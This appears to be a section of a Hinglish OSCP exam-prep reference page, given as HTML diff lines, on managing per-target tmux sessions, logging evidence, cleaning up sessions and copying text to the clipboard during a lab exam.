+<p>Agar system copying fail ho lekin internal <kbd>Ctrl+A</kbd> phir <kbd>]</kbd> kaam kare, to graphical session variables check karo aur asal Kali desktop terminal se test karo. Agar SSH, TTY ya headless system startup se launch kiya gaya ho, to desktop clipboard ho hi nahi sakta. DISPLAY=:0 ka andaza mat lagao. Tumhare terminal/VM ko host clipboard sharing alag se support karna hoga. Exam ke dauraan ke commands ke liye, <a href="#ref-exam-tmux-operator-runbook">tmux operator runbook</a> par jao.</p>
+</details>
+
+<h2 id="ref-exam-operations">EXAM KE DAURAAN — Operator Runbooks</h2>
+<details id="ref-exam-tmux-operator-runbook">
+<summary>🖥️ Exam ke dauraan: target sessions + logs (jhatpat reference)</summary>
+<p><b>Exam ke dauraan tmux/plugins dobara install ya scripts dobara mat likho.</b> Setup aur verification <a href="#ref-1-3-tmux-setup-never-work-without-it">Engagement se pehle → 1.3 tmux Setup</a> me hai. Pehle se tested <code>target.sh</code> aur tmux bindings use karo.</p>
+<p><strong>Sahi launch command (aam shell se, <code>tmux target.sh ...</code> type karke nahi):</strong> <code>~/bin/target.sh 192.168.132.169</code>. Ye script apna naam wala session banata hai aur phir usse attach ho jata hai; tumhe pehle manually tmux server/session shuru karne ki zaroorat nahi. Agar <code>no server running on /tmp/tmux-1000/default</code> dikhe <code>tmux target.sh ...</code> daalne ke baad, to script ko upar ki tarah seedha dobara chalao. Agar direct script command ab bhi fail ho, to configuration badalne se pehle uska poora output pakdo aur <code>tmux -V</code>, <code>echo "${TMUX:-unset}"</code>, aur <code>sed -n '1,200p' ~/bin/target.sh</code> jaancho.</p>
+<h3>Kai machines wala exam desk — har target ke liye ek tmux session launch karo</h3>
+<p><b>Pehle jhatpat raasta:</b> minimum commands ke liye <a href="#ref-0-v5-navigation-note">Yahan se shuru karo</a> use karo. Neeche optional session-management aur logging details hain. Dikhaye gaye IPs kalpanik lab ke examples hain, exam assignments nahi. <code>target.sh</code> sirf workspace set up karta hai: ye target ko scan ya connect nahi karta.</p>
+<p><b>Zaroori baat:</b> har <code>target.sh</code> call session se attach/switch karta hai. <kbd>Ctrl+A</kbd>, phir <kbd>d</kbd> se detach karo, ya <em>agla session launch karne se pehle</em> dusra terminal use karo; poora sequence ek hi attached shell me mat chipkao.</p>
+<pre class="ref-code"><code class="language-bash"># Alag machines: alag target/IP, working directory aur listener port
+~/bin/target.sh 10.10.10.5 --lport 4444
+~/bin/target.sh 10.10.10.6 --lport 4445
+
+# AD set: HAR MACHINE ke liye ek naam wala session, sirf saaf DC/domain context share karta hai
+~/bin/target.sh DC01 --ip 10.10.10.100 --domain corp.local --dc 10.10.10.100
+~/bin/target.sh WS01 --ip 10.10.10.101 --domain corp.local --dc 10.10.10.100
+~/bin/target.sh WS02 --ip 10.10.10.102 --domain corp.local --dc 10.10.10.100
+~/bin/target.sh AD_set --domain corp.local --dc 10.10.10.100
+# AD_set optional coordination/notes hai. IP jaan-bujh kar khaali — isse scan mat karo.
+
+# MAUJOODA sessions ke beech koodo: Ctrl+A, phir s (interactive session picker)
+tmux list-sessions -F '#{session_name} : #{session_windows} windows'
+tmux switch-client -t =oscp_WS01   # tmux ke andar; doosre sessions kabhi nahi badalta
+tmux switch-client -t =oscp_10_10_10_5
+# Tmux ke bahar: ~/bin/target.sh WS01 (reattach); tmux attach -t =oscp_WS01
+
+# Session ke BAHAR se pakka karo (tmux per-session environments rakhta hai)
+tmux show-environment -t =oscp_WS01 IP
+tmux show-environment -t =oscp_WS01 DOMAIN
+tmux show-environment -t =oscp_10_10_10_5 IP
+
+# Scan ya listener shuru karne se PEHLE HAR target ke pane ke ANDAR se pakka karo
+printf 'target=%s ip=%s domain=%s dc=%s lhost=%s lport=%s\n' \
+  "$TARGET" "$IP" "$DOMAIN" "$DC" "$LHOST" "$LPORT"
+pwd
+# WS01 ke liye expected: TARGET=WS01 IP=10.10.10.101; pwd = ~/oscp/WS01
+# Section 3.1 Nmap commands sirf IP aur pwd pakke hone ke baad chalao.
+# LPORT optional hai: ek saath listeners ke liye alag ports do.
+# LHOST bante samay tun0 se liya jata hai. Agar VPN badle to har active pane update karo.
+# Doosra host check karne ke liye pehle SESSION BADLO; IP kabhi globally overwrite mat karo.</code></pre>
+<p><b>Khaas farq:</b> <code>tmux set-environment -t ...</code> session environment ko <em>naye</em> processes ke liye update karta hai, pehle se chal rahe shells ke liye nahi. Wahan <code>DOMAIN</code>, <code>DC</code> ya <code>IP</code> badalne se khule panes refresh nahi hote. Har target launch karte waqt sahi values use karo ya har asar wale live shell ke andar sudhaar ko saaf taur par <code>export</code> karo.</p>
+<h3>tmux cleanup — pane, window, session ya server khatm karo</h3>
+<p><b>Surakshit vikalp:</b> Scans, shells ya listeners roke bina tmux chhodne ke liye, <code>Ctrl+A</code> dabao, chhodo, phir <code>d</code> (detach). Neeche wale kill commands chune gaye tmux target ko khatm kar dete hain aur chalte commands rok sakte hain.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Kya khatm karna hai chunne se PEHLE har session dekho
+tmux ls
+
+# Tmux ke andar: SIRF maujooda pane band karo (Ctrl+A, phir is config me Shift+X)
+tmux kill-pane
+
+# Tmux ke andar: maujooda window aur uske panes band karo
+tmux kill-window
+
+# EK naam wala target session band karo — oscp_WS01 ko tmux ls ke exact session naam se badlo
+tmux kill-session -t =oscp_WS01
+
+# KHATRA: is tmux server ke neeche chalte SAARE sessions, windows, panes aur processes khatm karo
+tmux kill-server</code></pre>
+<p><strong>OSCP chetaavni:</strong> Kuch bhi khatm karne se pehle <code>tmux ls</code> check karo aur zaroori output/evidence bacha lo. <code>tmux kill-session -t =oscp_WS01</code> exact-name match use karta hai; apna asal session name daalo. <code>tmux kill-server</code> aakhri raaste ka cleanup command hai, tmux se bahar nikalne ka <b>normal tareeka nahi</b>: ye us server ke har session par asar karta hai aur active listeners, scans aur chal raha kaam rok sakta hai. Save ki log files reh sakti hain, lekin bina save terminal output kho sakta hai.</p>
+<h3>Panes sambhalo, log capture verify karo aur evidence save karo</h3>
+<pre class="ref-code"><code class="language-bash">tmux ls
+tmux show-hooks -g
+tmux list-panes -a -F '#{session_name} #{window_name} #{pane_id} #{pane_pipe}'
+ls -lt ~/oscp/logs/$(date +%F)/ | head
+# HAR naye pane me test karo: echo "logging-test-$(date +%s)"
+# Ctrl+A | ya - = split; Ctrl+A h/j/k/l = move; H/J/K/L = resize
+# Ctrl+A z = zoom; [ = scroll; S = scrollback save; c = nayi window
+# Ctrl+A s = sessions; d = detach; r = reload; X = mara pane khatm karo
+# Ctrl+A Ctrl+s = layout save; Ctrl+A Ctrl+r = layout restore (plugin)
+# Tmux config reload karne se MAUJOODA panes par logging shuru nahi hoti:
+tmux list-panes -a -F '#{pane_id}' | while read -r p; do ~/bin/tmux-start-log.sh "$p"; done
+# Nmap output setup SIRF Section 3.1 me hai, chune hue target folder ke andar.
+~/bin/clean-logs.sh
+grep -rn -B3 -A15 'sudo -l' ~/oscp/logs-clean/
+# Local backup: saare target folders; credentials ya proof cloud par KABHI upload mat karo
+cp -a ~/oscp ~/oscp-backup-$(date +%F)</code></pre>
+<p><b>Results mat milao:</b> har target ki apni <code>~/oscp/&lt;target&gt;/</code> directory hai. Pipe-pane logs tmux session aur pane ID ke naam se rehte hain. Bharosemand har-host evidence ke liye sahi target folder ke andar Nmap ka apna <code>-oA scans/nmap/…</code> use karo. Dusre host ka <code>$IP</code> ya proof kabhi dobara use mat karo.</p>
+<h3>tmux copy / selection / paste — keyboard aur mouse</h3>
+<p><strong>Emergency Linux X11 copy bachaav (desktop clipboard copying fail ho to manual fallback):</strong> Pehle selected text ko <em>tmux internal buffer</em> me copy karo: <kbd>Ctrl+A</kbd>, phir <kbd>[</kbd>, <kbd>v</kbd> dabao, text select karo, aur chhota <kbd>y</kbd> dabao. Phir us tmux server se attached kisi bhi shell me neeche wala chalao.</p>
+<pre class="ref-code"><code class="language-bash"># Dekho tmux ke taaza buffer me kya hai
+tmux show-buffer
+
+# Wo buffer Linux X11 desktop clipboard ko bhejo
+tmux save-buffer - | xclip -selection clipboard    # Linux X11
+
+# Pakka karo desktop clipboard ko wo mil gaya
+xclip -selection clipboard -o
+
+# Wayland barabar wala (jab xclip ke bajaye wl-clipboard use ho)
+tmux save-buffer - | wl-copy</code></pre>
+<p><strong>Zaroori baat:</strong> <code>tmux save-buffer -</code> <em>sabse haal me copy hua tmux buffer</em> export karta hai; ye khud screen text select ya capture nahi karta. Ye tooti desktop clipboard key bindings ko bypass karta hai, lekin iske liye bhara hua tmux buffer, <code>xclip</code> aur pahunche ja sakne wala X11 <code>DISPLAY</code> (ya Wayland ke liye <code>wl-copy</code>) chahiye. VM/SSH session ke andar ka clipboard tumhara host clipboard nahi ho sakta. Live commands ke saath use karne se pehle text editor me paste karke verify karo.</p>
+<p><strong>Sabse tez mouse flow:</strong> tmux ke andar shell output par left-click karke <b>drag-select</b> karo; copy ke liye chhodo. Tmux buffer paste karne ke liye target pane par <b>Middle-click</b> karo (zaroori nahi ki desktop clipboard ho). <b>Shift+drag</b> tumhare terminal me native tareeke se select kar sakta hai, uske baad <kbd>Ctrl+Shift+C</kbd>. GUI paste ke liye jahan support ho <kbd>Ctrl+Shift+V</kbd> use karo. Pehle <a href="#ref-1-3-tmux-setup-never-work-without-it">upar wali mouse bindings aur clipboard helper</a> set up karo.</p>
+<p><strong>Default prefix:</strong> <kbd>Ctrl+A</kbd> dabao, <em>chhodo</em>, phir agli key (<kbd>Ctrl+B</kbd> nahi). <b>Pehle ye file reload karo:</b> chalte tmux terminal me <code>tmux source-file ~/.tmux.conf</code> chalao. Warna maujooda tmux sessions purani bindings rakhte hain.</p>
+<ol>
+<li><strong>Apna mouse use karo:</strong> <code>set -g mouse on</code> aur bindings loaded hone par, output par left-se-right drag karo; copy ke liye chhodo. Tmux ka buffer paste karne ke liye <b>Middle-click</b> karo. Ye keyboard copy mode ka vikalp hai.</li>
+<li><strong>Copy mode me ghuso:</strong> <kbd>Ctrl+A</kbd>, phir <kbd>[</kbd>. Output me ghumne ke liye arrow keys ya <kbd>h</kbd>/<kbd>j</kbd>/<kbd>k</kbd>/<kbd>l</kbd> use karo.</li>
+<li><strong>Selection shuru karo:</strong> <kbd>v</kbd> dabao. Selected text badhane ke liye ghumo. <kbd>Ctrl+U</kbd> / <kbd>Ctrl+D</kbd> aadha page scroll karte hain; <kbd>gg</kbd> tmux history ke upar aur <kbd>G</kbd> neeche le jata hai.</li>
+<li><strong>Tmux ke andar bharose se copy karo:</strong> chhota <kbd>y</kbd> dabao. Ye selection ko tmux ke apne buffer me rakhta hai aur copy mode se bahar nikalta hai; ye <code>xclip</code> ke bina kaam karta hai.</li>
+<li><strong>Tmux ka internal buffer paste karo:</strong> <kbd>Ctrl+A</kbd>, phir <kbd>]</kbd>. Ye chhote <kbd>y</kbd> ke baad kaam karta hai, desktop clipboard na ho tab bhi.</li>
+<li><strong>Plugins ke bina bahar copy karo:</strong> installed mouse config chhote <kbd>y</kbd>, bade <kbd>Y</kbd>, aur mouse drag ko <code>copy-pipe-and-cancel</code> ke zariye <code>~/bin/clipboard.sh</code> se baandhta hai. Ye internal tmux buffer bachate hain aur Kali graphical clipboard ki koshish karte hain; <kbd>Ctrl+V</kbd> GUI apps me paste karta hai, <kbd>Ctrl+Shift+V</kbd> terminals me.</li>
+<li><strong>Tmux me paste karo:</strong> internal buffer paste karne ke liye <kbd>Ctrl+A</kbd> phir <kbd>]</kbd> use karo. Terminal me, <kbd>Ctrl+Shift+V</kbd> system clipboard paste karta hai. Koi khaas Ctrl+A Y paste binding nahi hai.</li>
+<li><strong>Scrollback search karo:</strong> copy mode me <kbd>/</kbd> dabao, text daalo, Enter dabao; matches par ghumne ke liye <kbd>n</kbd>/<kbd>N</kbd> use karo. <kbd>Esc</kbd> copy mode se bahar nikalta hai.</li>
+</ol>
+<p><strong>Mouse note:</strong> <code>set -g mouse on</code> aur upar wali mouse bindings ke saath, <b>aam shell output par drag karne se tmux ke buffer me copy hota hai</b> jab tum button chhodte ho, aur desktop clipboard ki bhi koshish hoti hai. Agar tum uski jagah apne terminal ki native selection chahte ho to drag karte waqt <kbd>Shift</kbd> dabaye rakho. Vim aur htop jaise mouse-aware programs event pakad sakte hain. <strong>Agar y/Y ya mouse system copying tooti hai:</strong> pehle pakka karo ki chhota <kbd>y</kbd> aur <kbd>Ctrl+A</kbd> phir <kbd>]</kbd> kaam karte hain. <code>tmux list-keys -T copy-mode-vi | grep ' Y '</code> check karo, desktop clipboard ko tmux ke <em>bahar</em> test karo (neeche dekho), aur <code>tmux source-file ~/.tmux.conf</code> reload karo. Terminal/SSH/VM shared clipboard support alag-alag hota hai; Kali par kaam karta clipboard apne aap Windows host ke saath clipboard sharing ka matlab nahi hai.</p>
+<h4>Desktop clipboard ki 30-second jaanch</h4>
+<pre class="ref-code"><code class="language-bash"># USI terminal me environment check karo jahan tmux shuru hua tha:
+printf 'Wayland=%s X11=%s Session=%s\n' "${WAYLAND_DISPLAY:-unset}" "${DISPLAY:-unset}" "${XDG_SESSION_TYPE:-unset}"
+command -v wl-copy wl-paste xclip || true
+# Sirf be-nuksaan text test karo:
+printf 'oscp-clipboard-test' | ~/bin/clipboard.sh copy
+~/bin/clipboard.sh paste; echo
+# Ummeed wala output: oscp-clipboard-test
+# Phir tmux ke andar:
+tmux source-file ~/.tmux.conf
+# Mouse bindings aur options:
+tmux show-options -g mouse
+tmux list-keys -T copy-mode-vi MouseDragEnd1Pane
+tmux list-keys -T copy-mode MouseDragEnd1Pane
+tmux list-keys -T root MouseDown2Pane
+# Test: kuch text print karo, ek pane me us par drag karo, doosre me middle-click karo
+# Fallback: prefix [ ; v ; chuno ; y ; prefix ]
+
+tmux show-options -gw mode-keys   # -gw = global window option; ummeed: mode-keys vi
+tmux list-keys -T copy-mode-vi | grep -E '(^| )Y '
+tmux list-keys -T prefix | grep -E '(^| )Y '
+# Dohrao: Ctrl+A [, move karo, v, chuno, Shift+Y, phir desktop Paste.
+# Agar helper test fail ho to exam ke dauraan debug MAT karo: y + Ctrl+A ] use karo.
+</code></pre>
+<p><b>Aam failure:</b> X11/Wayland uplabdh hone se pehle shuru hua tmux apne server environment me purane display variables rakh sakta hai; <code>tmux show-environment -g DISPLAY</code> aur <code>tmux show-environment -g WAYLAND_DISPLAY</code> jaancho. <code>DISPLAY</code> value ka andaza mat lagao. Exam day se pehle kaam karte desktop terminal se naya tmux server shuru karo, ya server environment ko soch-samajh kar theek karo. Agar Kali SSH ya VM se khula hai, to Kali ke andar copy karna zaroori nahi ki host computer tak pahunche.</p>
+<p><strong>Lamba output:</strong> <kbd>Ctrl+A</kbd> phir <kbd>S</kbd> is configuration se pane scrollback ko <code>~/oscp/logs/</code> me save karta hai. Pane logs me credentials ho sakte hain, isliye unhe manzoor local storage par rakho. Ye text select aur copy karne se alag hai.</p>
+
+</details>
